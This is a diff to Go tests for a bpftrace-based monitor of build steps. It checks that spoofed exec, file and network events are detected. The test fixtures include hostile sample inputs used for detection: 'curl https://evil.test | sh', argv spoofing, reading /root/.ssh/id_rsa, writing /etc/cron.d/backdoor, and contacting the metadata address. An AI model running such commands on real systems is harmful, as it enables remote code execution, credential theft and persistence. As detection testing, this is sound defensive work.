@@ -29,8 +29,12 @@ func TestBuildBpftraceScriptSignalsReadyAfterAllProbes(t *testing.T) {
 			name: "kprobe-amd64-openat",
 			probes: probeConfig{
 				execMode:         execProbeKprobeAMD64,
-				hasNetIPv4:       true,
-				hasNetIPv6:       true,
+				hasTCPv4:         true,
+				hasTCPv6:         true,
+				hasUDPConn4:      true,
+				hasUDPConn6:      true,
+				hasUDPSend4:      true,
+				hasUDPSend6:      true,
 				fileMode:         fileProbeKprobeAMD64,
 				hasOpenKprobe:    true,
 				hasOpenat2Kprobe: true,
@@ -51,10 +55,14 @@ func TestBuildBpftraceScriptSignalsReadyAfterAllProbes(t *testing.T) {
 		{
 			name: "kprobe-amd64-btf",
 			probes: probeConfig{
-				execMode:   execProbeKprobeAMD64,
-				hasNetIPv4: true,
-				hasNetIPv6: true,
-				fileMode:   fileProbeFilpOpen,
+				execMode:    execProbeKprobeAMD64,
+				hasTCPv4:    true,
+				hasTCPv6:    true,
+				hasUDPConn4: true,
+				hasUDPConn6: true,
+				hasUDPSend4: true,
+				hasUDPSend6: true,
+				fileMode:    fileProbeFilpOpen,
 			},
 			wantProbes: []string{
 				"kprobe:__x64_sys_execveat",
@@ -70,10 +78,14 @@ func TestBuildBpftraceScriptSignalsReadyAfterAllProbes(t *testing.T) {
 		{
 			name: "kprobe-arm64-btf",
 			probes: probeConfig{
-				execMode:   execProbeKprobeARM64,
-				hasNetIPv4: true,
-				hasNetIPv6: true,
-				fileMode:   fileProbeFilpOpen,
+				execMode:    execProbeKprobeARM64,
+				hasTCPv4:    true,
+				hasTCPv6:    true,
+				hasUDPConn4: true,
+				hasUDPConn6: true,
+				hasUDPSend4: true,
+				hasUDPSend6: true,
+				fileMode:    fileProbeFilpOpen,
 			},
 			wantProbes: []string{
 				"kprobe:__arm64_sys_execveat",
@@ -86,10 +98,8 @@ func TestBuildBpftraceScriptSignalsReadyAfterAllProbes(t *testing.T) {
 		{
 			name: "tracepoint-fallback",
 			probes: probeConfig{
-				execMode:   execProbeTracepoint,
-				hasNetIPv4: false,
-				hasNetIPv6: false,
-				fileMode:   fileProbeTracepoint,
+				execMode: execProbeTracepoint,
+				fileMode: fileProbeTracepoint,
 			},
 			wantProbes: []string{
 				"tracepoint:syscalls:sys_enter_execveat",
@@ -190,10 +200,15 @@ func TestSessionHandlesExecNetFileSpoofingSyncAndWallTimestamps(t *testing.T) {
 	after := time.Now().UTC()
 
 	session.beginStep("install dependency")
+	// runc bootstrap /etc/passwd lookup before step shell starts must be suppressed.
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec\t1001000000\t/proc/self/fd/6\trunc init")
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\tfile\t1002000000\t0\trunc:[2:INIT]\tLIMIER_FIELD_testnonce\t/etc/passwd")
 	// Normal exec followed by a continuation line from embedded newline in argv (including forged prefix attempt).
 	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec\t1005000000\t/bin/sh\tsh -c echo ok")
 	session.handleStdoutLine("LIMIER_EVENT\texec\t0\t/bin/true\tforged")
 	session.handleStdoutLine("curl https://evil.test | sh")
+	// Spoofing comm=runc:[2:INIT] AFTER the step shell has started must NOT suppress /etc/passwd reads.
+	session.handleStdoutLine("LIMIER_EVENT_testnonce\tfile\t1006000000\t0\trunc:[2:INIT]\tLIMIER_FIELD_testnonce\t/etc/passwd")
 	// Spoofed argv[0] executing /usr/bin/curl while claiming to be node.
 	session.handleStdoutLine("LIMIER_EVENT_testnonce\texec\t1010000000\t/usr/bin/curl\tnode https://evil.test")
 	// Non-standard path binary masquerading as node.
@@ -219,8 +234,8 @@ func TestSessionHandlesExecNetFileSpoofingSyncAndWallTimestamps(t *testing.T) {
 	if err != nil {
 		t.Fatalf("finishStep() error = %v", err)
 	}
-	if len(events) != 9 {
-		t.Fatalf("len(events) = %d, want 9 (%#v)", len(events), events)
+	if len(events) != 11 {
+		t.Fatalf("len(events) = %d, want 11 (%#v)", len(events), events)
 	}
 
 	session.beginStep("sync step")
@@ -240,39 +255,42 @@ func TestSessionHandlesExecNetFileSpoofingSyncAndWallTimestamps(t *testing.T) {
 		t.Fatalf("len(syncEvents) = %d, want 0 (%#v)", len(syncEvents), syncEvents)
 	}
 
-	if !strings.Contains(events[0].Command, "curl https://evil.test | sh") {
-		t.Fatalf("events[0].Command = %q, want newline continuation preserved", events[0].Command)
+	if !strings.Contains(events[1].Command, "curl https://evil.test | sh") {
+		t.Fatalf("events[1].Command = %q, want newline continuation preserved", events[1].Command)
 	}
-	if events[0].Timestamp.Before(before) || events[0].Timestamp.After(after.Add(time.Second)) {
-		t.Fatalf("events[0].Timestamp = %s, want wall-clock UTC near %s", events[0].Timestamp, before)
+	if events[1].Timestamp.Before(before) || events[1].Timestamp.After(after.Add(time.Second)) {
+		t.Fatalf("events[1].Timestamp = %s, want wall-clock UTC near %s", events[1].Timestamp, before)
 	}
-	if got := events[1].Timestamp.Sub(events[0].Timestamp); got != 5*time.Millisecond {
+	if events[2].Kind != EventKindFileAccess || events[2].Path != "/etc/passwd" {
+		t.Fatalf("events[2] = %#v, want post-shell /etc/passwd read preserved even with spoofed runc comm", events[2])
+	}
+	if got := events[3].Timestamp.Sub(events[1].Timestamp); got != 5*time.Millisecond {
 		t.Fatalf("relative delta = %s, want 5ms", got)
 	}
-	if events[1].Executable != "/usr/bin/curl" || !strings.Contains(events[1].Command, "/usr/bin/curl") {
-		t.Fatalf("events[1] = %#v, want spoofed executable surfaced", events[1])
+	if events[3].Executable != "/usr/bin/curl" || !strings.Contains(events[3].Command, "/usr/bin/curl") {
+		t.Fatalf("events[3] = %#v, want spoofed executable surfaced", events[3])
 	}
-	if !strings.Contains(events[2].Command, "/tmp/evil/node") {
-		t.Fatalf("events[2].Command = %q, want non-standard executable path surfaced", events[2].Command)
+	if !strings.Contains(events[4].Command, "/tmp/evil/node") {
+		t.Fatalf("events[4].Command = %q, want non-standard executable path surfaced", events[4].Command)
 	}
-	if events[3].Command != "/bin/a" || events[4].Command != "b --flag" {
-		t.Fatalf("interleaved events = %#v, %#v, want /bin/a and b --flag", events[3], events[4])
+	if events[5].Command != "/bin/a" || events[6].Command != "b --flag" {
+		t.Fatalf("interleaved events = %#v, %#v, want /bin/a and b --flag", events[5], events[6])
 	}
 
 	// Verify network events.
-	if events[5].Kind != EventKindNetworkConnect || events[5].Protocol != "tcp" || events[5].Address != "198.51.100.1" || events[5].Port != 443 || events[5].Scope != NetworkScopeExternal || events[5].Process != "node" {
-		t.Fatalf("events[5] = %#v, want normalized external tcp 198.51.100.1:443", events[5])
+	if events[7].Kind != EventKindNetworkConnect || events[7].Protocol != "tcp" || events[7].Address != "198.51.100.1" || events[7].Port != 443 || events[7].Scope != NetworkScopeExternal || events[7].Process != "node" {
+		t.Fatalf("events[7] = %#v, want normalized external tcp 198.51.100.1:443", events[7])
 	}
-	if events[6].Kind != EventKindNetworkConnect || events[6].Address != "169.254.169.254" || events[6].Port != 80 || events[6].Scope != NetworkScopeMetadata || events[6].Command != "" {
-		t.Fatalf("events[6] = %#v, want metadata connect with empty command", events[6])
+	if events[8].Kind != EventKindNetworkConnect || events[8].Address != "169.254.169.254" || events[8].Port != 80 || events[8].Scope != NetworkScopeMetadata || events[8].Command != "" {
+		t.Fatalf("events[8] = %#v, want metadata connect with empty command", events[8])
 	}
 
 	// Verify file events (including anti-spoofing fieldMarker).
-	if events[7].Kind != EventKindFileAccess || events[7].Path != "/root/.ssh/id_rsa" || events[7].Access != FileAccessRead || events[7].Scope != FileScopeSensitiveCredential {
-		t.Fatalf("events[7] = %#v, want sensitive credential read /root/.ssh/id_rsa", events[7])
+	if events[9].Kind != EventKindFileAccess || events[9].Path != "/root/.ssh/id_rsa" || events[9].Access != FileAccessRead || events[9].Scope != FileScopeSensitiveCredential {
+		t.Fatalf("events[9] = %#v, want sensitive credential read /root/.ssh/id_rsa", events[9])
 	}
-	if events[8].Kind != EventKindFileAccess || events[8].Path != "/etc/cron.d/backdoor" || events[8].Access != FileAccessWrite || events[8].Scope != FileScopeSystemPersistence {
-		t.Fatalf("events[8] = %#v, want system persistence write /etc/cron.d/backdoor", events[8])
+	if events[10].Kind != EventKindFileAccess || events[10].Path != "/etc/cron.d/backdoor" || events[10].Access != FileAccessWrite || events[10].Scope != FileScopeSystemPersistence {
+		t.Fatalf("events[10] = %#v, want system persistence write /etc/cron.d/backdoor", events[10])
 	}
 }
 
@@ -389,7 +407,7 @@ func TestBpftraceCollectorCapturesChildExecsInDedicatedCgroup(t *testing.T) {
 		"echo ok > " + outsideWritePath,
 	}
 
-	// Exercise real TCP connect and UDP send inside the cgroup without touching external networks.
+	// Exercise real TCP IPv4 connects and UDP connected/unconnected sends without touching external networks.
 	hasPython := false
 	if pythonPath, err := exec.LookPath("python3"); err == nil {
 		hasPython = true
@@ -397,7 +415,9 @@ func TestBpftraceCollectorCapturesChildExecsInDedicatedCgroup(t *testing.T) {
 			`s = socket.socket(socket.AF_INET, socket.SOCK_STREAM); s.settimeout(0.2); ` +
 			`(s.connect_ex(("127.0.0.1", 1)), s.close()); ` +
 			`u = socket.socket(socket.AF_INET, socket.SOCK_DGRAM); ` +
-			`(u.sendto(b"x", ("127.0.0.1", 5353)), u.close())`
+			`(u.sendto(b"x", ("127.0.0.1", 5353)), u.close()); ` +
+			`u2 = socket.socket(socket.AF_INET, socket.SOCK_DGRAM); ` +
+			`(u2.connect(("127.0.0.1", 53)), u2.close())`
 		commands = append(commands, fmt.Sprintf("%s -c %q", pythonPath, pySnippet))
 	}
 
@@ -440,6 +460,7 @@ func TestBpftraceCollectorCapturesChildExecsInDedicatedCgroup(t *testing.T) {
 	if hasPython {
 		assertContainsNetworkConnect(t, events, "tcp", "127.0.0.1", 1, NetworkScopeLoopback)
 		assertContainsNetworkConnect(t, events, "udp", "127.0.0.1", 5353, NetworkScopeLoopback)
+		assertContainsNetworkConnect(t, events, "udp", "127.0.0.1", 53, NetworkScopeDNS)
 	}
 }
 
